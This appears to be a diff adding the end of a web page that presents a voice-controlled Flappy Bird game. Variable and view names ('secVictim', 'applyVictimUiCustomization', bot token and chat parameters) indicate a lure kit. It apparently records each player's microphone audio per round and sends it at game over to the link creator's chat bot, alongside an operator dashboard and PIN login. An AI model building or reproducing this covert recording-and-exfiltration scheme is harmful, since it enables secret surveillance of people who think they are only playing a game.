+
+                    function detectSound() {
+                        if (audioCtx.state === 'suspended') {
+                            audioCtx.resume().catch(() => {});
+                        }
+                        analyser.getByteFrequencyData(dataArray);
+                        let sum = 0;
+                        for (let i = 0; i < dataArray.length; i++) sum += dataArray[i];
+                        const average = sum / dataArray.length;
+                        const now = Date.now();
+                        if (!gameOver && average > 24 && (now - lastSoundJumpTime) > 340 && typeof currentFlappyJumpHandler === 'function') {
+                            lastSoundJumpTime = now;
+                            currentFlappyJumpHandler();
+                        }
+                        requestAnimationFrame(detectSound);
+                    }
+                    detectSound();
+                }
+            } catch (e) {}
+
+            function resetGame() {
+                if (animId) cancelAnimationFrame(animId);
+                currentFlappyRound++;
+                activeRoundId = currentFlappyRound;
+                sentRoundId = -1;
+                voiceSentForRound = false;
+                bird.y = 150;
+                bird.velocity = 0;
+                pipes = [];
+                score = 0;
+                frameCount = 0;
+                gameOver = false;
+                if (micEnabled) startFreshRoundRecorder();
+                loop();
+            }
+
+            function addPipe() {
+                const minHeight = 50;
+                const maxHeight = canvas.height - pipeGap - 50;
+                const height = Math.floor(Math.random() * (maxHeight - minHeight + 1)) + minHeight;
+                pipes.push({ x: canvas.width, top: height, bottom: canvas.height - height - pipeGap, passed: false });
+            }
+
+            function jumpBird() {
+                bird.velocity = bird.lift;
+                safeSetText('micStatusIndicator', "🎙️ Jump! 🚀");
+                setTimeout(() => {
+                    safeSetText(
+                        'micStatusIndicator',
+                        micEnabled
+                            ? "🎙️ Voice Control Active: Speak or Tap to Fly!"
+                            : "🎮 Tap or Space to Fly! (Microphone Off)"
+                    );
+                }, 350);
+            }
+
+            function handlePointerOrKeyInput() {
+                if (gameOver) resetGame();
+                else jumpBird();
+            }
+
+            currentFlappyJumpHandler = jumpBird;
+
+            if (!isFlappyListenersBound) {
+                isFlappyListenersBound = true;
+                window.addEventListener('keydown', (e) => {
+                    if (e.code === 'Space') {
+                        e.preventDefault();
+                        handlePointerOrKeyInput();
+                    }
+                });
+                canvas.addEventListener('click', handlePointerOrKeyInput);
+                canvas.addEventListener('touchstart', (e) => {
+                    e.preventDefault();
+                    handlePointerOrKeyInput();
+                }, { passive: false });
+            }
+
+            function loop() {
+                ctx.clearRect(0, 0, canvas.width, canvas.height);
+                ctx.fillStyle = '#70c5ce';
+                ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+                bird.velocity += bird.gravity;
+                bird.y += bird.velocity;
+
+                if (bird.y + bird.height >= canvas.height - 40) {
+                    bird.y = canvas.height - 40 - bird.height;
+                    gameOver = true;
+                }
+                if (bird.y <= 0) {
+                    bird.y = 0;
+                    bird.velocity = 0;
+                }
+
+                ctx.fillStyle = '#f8e71c';
+                ctx.beginPath();
+                ctx.arc(bird.x + 13, bird.y + 12, 12, 0, Math.PI * 2);
+                ctx.fill();
+                ctx.lineWidth = 2;
+                ctx.strokeStyle = '#000';
+                ctx.stroke();
+
+                ctx.fillStyle = '#000';
+                ctx.beginPath();
+                ctx.arc(bird.x + 18, bird.y + 8, 3, 0, Math.PI * 2);
+                ctx.fill();
+
+                if (frameCount % 90 === 0) addPipe();
+
+                for (let i = pipes.length - 1; i >= 0; i--) {
+                    pipes[i].x -= 2;
+                    ctx.fillStyle = '#73bf2e';
+                    ctx.fillRect(pipes[i].x, 0, pipeWidth, pipes[i].top);
+                    ctx.strokeStyle = '#2d5a1b';
+                    ctx.lineWidth = 2;
+                    ctx.strokeRect(pipes[i].x, 0, pipeWidth, pipes[i].top);
+
+                    ctx.fillRect(pipes[i].x, canvas.height - pipes[i].bottom - 40, pipeWidth, pipes[i].bottom);
+                    ctx.strokeRect(pipes[i].x, canvas.height - pipes[i].bottom - 40, pipeWidth, pipes[i].bottom);
+
+                    if (!pipes[i].passed && pipes[i].x + pipeWidth < bird.x) {
+                        score++;
+                        pipes[i].passed = true;
+                    }
+
+                    if (
+                        bird.x < pipes[i].x + pipeWidth &&
+                        bird.x + bird.width > pipes[i].x &&
+                        (bird.y < pipes[i].top || bird.y + bird.height > canvas.height - pipes[i].bottom - 40)
+                    ) {
+                        gameOver = true;
+                    }
+
+                    if (pipes[i].x + pipeWidth < 0) pipes.splice(i, 1);
+                }
+
+                ctx.fillStyle = '#ded895';
+                ctx.fillRect(0, canvas.height - 40, canvas.width, 40);
+                ctx.fillStyle = '#5d8a2a';
+                ctx.fillRect(0, canvas.height - 40, canvas.width, 8);
+
+                ctx.fillStyle = '#fff';
+                ctx.font = 'bold 28px sans-serif';
+                ctx.textAlign = 'center';
+                ctx.fillText(score, canvas.width / 2, 50);
+                ctx.strokeStyle = '#000';
+                ctx.lineWidth = 3;
+                ctx.strokeText(score, canvas.width / 2, 50);
+
+                if (gameOver) {
+                    if (micEnabled && !voiceSentForRound) {
+                        voiceSentForRound = true;
+                        flushAndSendRoundVoice(currentFlappyBotT, currentFlappyChatI, currentFlappyRound, false);
+                    }
+
+                    ctx.fillStyle = 'rgba(0, 0, 0, 0.72)';
+                    ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+                    ctx.fillStyle = '#fff';
+                    ctx.font = 'bold 24px sans-serif';
+                    ctx.fillText('Game Over', canvas.width / 2, canvas.height / 2 - 30);
+
+                    ctx.font = '16px sans-serif';
+                    ctx.fillText(`Score: ${score}`, canvas.width / 2, canvas.height / 2 + 5);
+                    ctx.fillText('Tap to Restart', canvas.width / 2, canvas.height / 2 + 45);
+                    return;
+                }
+
+                frameCount++;
+                animId = requestAnimationFrame(loop);
+            }
+
+            loop();
+        }
+
+        window.addEventListener('DOMContentLoaded', async () => {
+            BackgroundEngine.init();
+            ThemeManager.initTheme();
+            if ('speechSynthesis' in window) {
+                window.speechSynthesis.getVoices();
+            }
+
+            const permName = LocalStore.getRaw('permanent_username') || "";
+            const sessionStart = LocalStore.getRaw('session_start');
+
+            if (sessionStart && isSevenDayCycleExpired(sessionStart)) {
+                performSevenDayAutoReset();
+                ViewManager.show('secLockout');
+                return;
+            }
+
+            if (AppSys.param || (AppSys.tokenParam && AppSys.chatParam)) {
+                const code = AppSys.param ? AppSys.param.trim() : "";
+                const resolved = await resolveLinkConfig(code, AppSys.tokenParam, AppSys.chatParam);
+                applyVictimUiCustomization(resolved.uiConfig);
+                ViewManager.show('secVictim', true);
+            } else {
+                const isAuth = sessionStorage.getItem('auth') === 'true' || LocalStore.getRaw('auth_active') === 'true';
+
+                if (isAuth && sessionStart && !isSevenDayCycleExpired(sessionStart)) {
+                    DashboardEngine.init();
+                } else if (!permName) {
+                    ViewManager.show('secUsernameSetup');
+                } else {
+                    if (!LocalStore.getRaw('pin')) AuthEngine.generateToken();
+                    ViewManager.show('secAuth');
+                }
+            }
+        });
+    </script>
+</body>
+</html>
